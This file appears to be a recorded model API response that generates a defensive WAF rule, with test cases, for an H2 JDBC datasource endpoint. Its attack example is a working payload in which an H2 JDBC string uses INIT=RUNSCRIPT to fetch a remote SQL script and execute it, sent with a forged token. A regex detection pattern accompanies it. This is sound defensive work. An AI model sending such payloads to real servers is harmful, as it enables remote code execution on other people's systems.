@@ -1,0 +1,107 @@
+{
+ "request_sha256": "3d590dfaeb86fc573a8b390d5d686815351c9692a93f6b92e46c794a82f540d6",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "attack_examples": [
+          {
+           "target": "/api/datasource/validate",
+           "body": "{\"type\":\"h2\",\"name\":\"test\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;INIT=RUNSCRIPT FROM 'http://127.0.0.1/poc.sql'\\\",\\\"driver\\\":\\\"org.h2.Driver\\\"}\"}",
+           "headers": [
+            {
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.invalid_signature",
+             "name": "X-DE-TOKEN"
+            }
+           ],
+           "method": "POST",
+           "content_type": "application/json"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasource/validate",
+           "body": "{\"type\":\"mysql\",\"name\":\"test\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:mysql://localhost:3306/test\\\",\\\"driver\\\":\\\"com.mysql.jdbc.Driver\\\"}\"}",
+           "headers": [
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.valid_signature"
+            }
+           ],
+           "content_type": "application/json"
+          }
+         ],
+         "rules": [
+          {
+           "rationale": "Block database configuration requests containing H2 INIT= or RUNSCRIPT parameters in configuration argument.",
+           "path": "/",
+           "methods": [
+            "POST",
+            "PUT"
+           ],
+           "conditions": [
+            {
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ],
+             "target": "ARGS:configuration",
+             "operator": "rx",
+             "value": "init\\s*=|runscript"
+            }
+           ],
+           "path_match": "any"
+          }
+         ],
+         "spec": {
+          "attacker_inputs": "Datasource configuration JSON with jdbc parameter containing H2 INIT= or RUNSCRIPT via POST/PUT requests",
+          "legitimate_traffic": "Legitimate datasource configurations for MySQL, PostgreSQL, Oracle, etc. without database initialization script execution commands.",
+          "capability": "Execute arbitrary code via H2 JDBC connection INIT parameter.",
+          "vuln_class": "other",
+          "input_locations": [
+           "json_body"
+          ],
+          "invariant": "Datasource JDBC connection strings must not contain database initialization script execution commands (INIT, RUNSCRIPT).",
+          "surface_scope": "global_middleware",
+          "methods": [
+           "POST",
+           "PUT"
+          ]
+         }
+        },
+        "id": "call_683739919565896006"
+       },
+       "thoughtSignature": "EtALCs0LAVjVB3trdTqC/cUCzi2icggkfQZ+pxrmOE2f1aSoEy6aH0W5xjQNH2kTtVGeVd0gSXqr2IlrK+dXkz6s6iRAMzydpR6nZ7cB9dgt2oMljWdzIbGjUO+yxkSDD9e6EpcZ70vIMv1zfdlNrPSW8XcHKpqC7vUWigy2nnyT4ewBfq645p2U+HLkvSuHARhXk0hcPFYC/Fj5Ac/LoMY9JHhdsmptIpUoqGojrsC+8Ac31idux3zf5eR21TExZDJtXX5VsFAmGFd/7Aj/KvK1Sb5OjZZOvPV6YvgtQ6jF/hlgvjg20vw1NTHZ6P8IWsP31IEJoazgAejsVBbylUfEZs5LZrAKENqLC9cLzWmKJQvzhs5N98sFfLP74CextDiBhMmsjhvRy9zfKyynE2aNGd4kjR82alzz/NmwphTgWhJEp2KhBbjWdKkeivoVppul3G/4pH9heq80h1+B3fx6yoK3Z2ILy5mKQIVmBRd3ggiAW18iAdSbx1mvT4THBKXzktQVNg6LfQkmykaSWlFJTHbS0p7NyMW6NFd33OrHxpum3aoIi5i8jGjd7IY9VxlFKHfTJvSzsUQnk8stfEKHI3rmNZNSxvClET3dXhftUgWNtbugtXJ04U8JnVBZauAyycnKPwDHoe8cQ+sxU7gOEDR5iRLc4L52S5ZLzkLbrIodpI/S+IlApChsWdHR2urOzCSY3+yxKnAQ74U0u30Bc7X6cSFQj41Z4D9E8VBLfVAFiD68IAw7brkiNynODM2o6qYQ6oQowPFcXa2/IufOhBYANRjlgCzx1RUDuE63o48/ymSbWqbBPnF/eXJ7bGbCI5fjuXMY5CaXr1iOw/ZkN6IPON5ZFWMq7Uao2uuEH1CF8zBE9Mcs8xlTuMQGI6EHXj130Fdwjq6XZFa1Dhciuva2c9hALGpjb9ZGbYOxtah1pQDxYD3fwcQKvPVqsVTAPprgOEWo4Kpf9g1PFrbHQtsxNeiTkZ/S2P0y5kGrklSv4IM01/zQqSIHUZoMdK5XNq0FEC+M7BTrAqBVhLAeToR5qtZQqHZ0TUi8K7hl7DSPb5ldk9IV8QPYCCjMKgaMF/Sk0eW+RafCYwa2oh2h0diNRu1EjzPfzUK+zE7Ox10kgVa5WvVOpN4z3bBU8IpjvGF20/b0iw2NhVjmX0J6caRfS2vw+xKmhTGFm94P0ckTbK+S1xEKZHsHzSuoJ00dckyqcaQXtbv1DDkE+DheQDzTRzvCFOJRq0QKooblZ+jB7pJbgEdlqNNXYgLY+poG3E5LcJkP28L1n5POTWaOcV4GuT71rl37rZaQWNES8esb5wsnwnsYwIzAYdHjcsZLFLuk/Xdq7EXTZrZqsjSZ2r2EHDlSdCX78xLsb0YDs6BtujW23x7rxlcgaAc74YG675wGDxy5AA3mQcgzOrUyqfoawYM381xBdvXLr9KU8X+kWrCgnJklNPQinJ5W/z+8GRm+dnmeQHnO1MsH2N4jCr2a4Wm9gE14H6QJGGwDzEQDXr1rDsIl2ye30STUM0AsO6tCdaYdMzy/zSZts7iAQFb0wvqSLPchD6QhOWDlw8sUEkMzO+xuSaqJrgHKick4AQZHOTPonV4C/uD5j/WjDxw3m/dZUV4BSNrJDe5eULVhB2X+2lzL5vAeKf02mM+WWKFcU8iUKi6bUogAyIyCVIn2Y/PGaDQ2GOrlJ6ow1hyraTpCStuyW+KZ9AT3EvqMcSpK1CIxjBsJkTl7ktlVCdu9ZIcB5SZZOR5K2uEtLIqCA67UKzP5aKKNSAimGaU7iChFnu2CRSB15O4OO+yLhlov0JH8oFbljNhKXUgrVhBuwUDnBuDA+NBX4JUn3q++bh0KeWy6eyfcWjGiCcl56zAMp3mohF5W/NJcTG7W6F0vbwqAxSSxbjvgyggN4fLDw/x8vOd5rIvViWOsqwZufr5miE/N6YVNBYH8+GmhkUgMLNjH3sN1ddRmD9/tX6h4"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 13290,
+   "candidatesTokenCount": 540,
+   "totalTokenCount": 14196,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 13290
+    }
+   ],
+   "thoughtsTokenCount": 366,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "sEsUa82OHfnTnsEP2qeyyA0"
+ }
+}
